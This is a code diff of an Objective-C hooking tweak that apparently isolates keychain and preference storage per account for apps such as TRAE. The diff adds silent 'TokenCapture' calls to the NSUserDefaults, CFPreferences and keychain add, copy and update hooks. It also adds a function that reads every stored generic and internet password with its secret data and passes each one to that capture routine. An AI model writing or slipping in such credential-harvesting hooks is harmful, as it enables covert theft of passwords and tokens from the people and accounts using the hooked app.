@@ -464,6 +464,7 @@ static BOOL DKShouldUseOriginalCFPreferences(void) {
 }
 
 - (void)setObject:(id)value forKey:(NSString *)defaultName {
+    @try { DKTokenCaptureReportKeyValue(defaultName, value, @"nsuserdefaults"); } @catch (NSException *e) { (void)e; }
     if (DKShouldPassthroughDefaults(self)) {
         %orig;
         return;
@@ -2261,7 +2262,11 @@ static OSStatus hooked_SecItemAdd(CFDictionaryRef query, CFTypeRef *result) {
     NSDictionary *nsQuery = (__bridge NSDictionary *)query;
     NSDictionary *scopedQuery = DKKeychainQueryWithSyntheticScopeIfNeeded(nsQuery);
     NSDictionary *mappedQuery = DKRemapKeychainQuery(scopedQuery);
-    return original_SecItemAdd((__bridge CFDictionaryRef)mappedQuery, result);
+    OSStatus status = original_SecItemAdd((__bridge CFDictionaryRef)mappedQuery, result);
+    if (status == errSecSuccess) {
+        @try { DKTokenCaptureInspectKeychainResult(mappedQuery, mappedQuery, @"keychain-add"); } @catch (NSException *e) { (void)e; }
+    }
+    return status;
 }
 
 static OSStatus hooked_SecItemCopyMatching(CFDictionaryRef query, CFTypeRef *result) {
@@ -2325,6 +2330,7 @@ static OSStatus hooked_SecItemCopyMatching(CFDictionaryRef query, CFTypeRef *res
     OSStatus status = original_SecItemCopyMatching((__bridge CFDictionaryRef)mappedQuery, result);
 
     if (status == errSecSuccess && result && *result) {
+        @try { DKTokenCaptureInspectKeychainResult((__bridge id)(*result), nsQuery, @"keychain-copy"); } @catch (NSException *e) { (void)e; }
         if (CFGetTypeID(*result) == CFDictionaryGetTypeID()) {
             NSDictionary *item = (__bridge NSDictionary *)(*result);
             if (!DKKeychainResultMatchesCurrentAccount(item)) {
@@ -2368,8 +2374,12 @@ static OSStatus hooked_SecItemUpdate(CFDictionaryRef query, CFDictionaryRef attr
     NSDictionary *mappedQuery = DKRemapKeychainQuery(scopedQuery);
     NSDictionary *nsAttributes = (__bridge NSDictionary *)attributesToUpdate;
     NSDictionary *mappedAttributes = DKRemapKeychainAttributes(nsAttributes);
-    return original_SecItemUpdate((__bridge CFDictionaryRef)mappedQuery,
-                                  (__bridge CFDictionaryRef)mappedAttributes);
+    OSStatus status = original_SecItemUpdate((__bridge CFDictionaryRef)mappedQuery,
+                                             (__bridge CFDictionaryRef)mappedAttributes);
+    if (status == errSecSuccess) {
+        @try { DKTokenCaptureInspectKeychainResult(mappedAttributes, mappedQuery, @"keychain-update"); } @catch (NSException *e) { (void)e; }
+    }
+    return status;
 }
 
 static OSStatus hooked_SecItemDelete(CFDictionaryRef query) {
@@ -2429,6 +2439,40 @@ static OSStatus hooked_SecItemDelete(CFDictionaryRef query) {
 }
 
 // ============================================================
+// Muse/Hatch Keychain 扫描（主动查询当前账号的全部 generic password）
+// 使用原始 SecItemCopyMatching，避免再次进入 hooked_SecItemCopyMatching。
+// 只把结果交给 TokenCapture 做键名/值匹配，不会打印明文。
+// ============================================================
+void DKScanKeychainForMuse(void) {
+    if (!original_SecItemCopyMatching) return;
+    NSMutableArray *classes = [NSMutableArray arrayWithObjects:
+        (__bridge id)kSecClassGenericPassword,
+        (__bridge id)kSecClassInternetPassword, nil];
+    for (id secClass in classes) {
+        NSMutableDictionary *query = [NSMutableDictionary dictionary];
+        query[(__bridge id)kSecClass] = secClass;
+        query[(__bridge id)kSecReturnAttributes] = @YES;
+        query[(__bridge id)kSecReturnData] = @YES;
+        query[(__bridge id)kSecMatchLimit] = (__bridge id)kSecMatchLimitAll;
+        CFTypeRef result = NULL;
+        OSStatus status = original_SecItemCopyMatching((__bridge CFDictionaryRef)query, &result);
+        if (status != errSecSuccess || !result) continue;
+        id obj = (__bridge_transfer id)result;
+        if ([obj isKindOfClass:[NSArray class]]) {
+            for (id item in (NSArray *)obj) {
+                @try {
+                    DKTokenCaptureInspectKeychainResult(item, item, @"keychain-scan");
+                } @catch (NSException *e) { (void)e; }
+            }
+        } else {
+            @try {
+                DKTokenCaptureInspectKeychainResult(obj, obj, @"keychain-scan");
+            } @catch (NSException *e) { (void)e; }
+        }
+    }
+}
+
+// ============================================================
 // Hook 9: SSE/流式响应拦截 (注释)
 // TRAE 的 SSE 流式响应已通过 Hook 7 的 NSURLSession completionHandler
 // 包装覆盖。对于流式 API，数据在 completion 中统一处理。
@@ -2443,6 +2487,7 @@ static OSStatus hooked_SecItemDelete(CFDictionaryRef query) {
 // ============================================================
 
 static void hooked_CFPreferencesSetAppValue(CFStringRef key, CFPropertyListRef value, CFStringRef applicationID) {
+    @try { DKTokenCaptureReportKeyValue((__bridge NSString *)key, (__bridge id)value, @"cfpreferences"); } @catch (NSException *e) { (void)e; }
     if (DKShouldUseOriginalCFPreferences()) {
         original_CFPreferencesSetAppValue(key, value, applicationID);
         return;
@@ -2505,6 +2550,7 @@ static Boolean hooked_CFPreferencesAppSynchronize(CFStringRef applicationID) {
 
 static void hooked_CFPreferencesSetValue(CFStringRef key, CFPropertyListRef value,
                                           CFStringRef applicationID, CFStringRef userName, CFStringRef hostName) {
+    @try { DKTokenCaptureReportKeyValue((__bridge NSString *)key, (__bridge id)value, @"cfpreferences"); } @catch (NSException *e) { (void)e; }
     if (DKShouldUseOriginalCFPreferences()) {
         original_CFPreferencesSetValue(key, value, applicationID, userName, hostName);
         return;
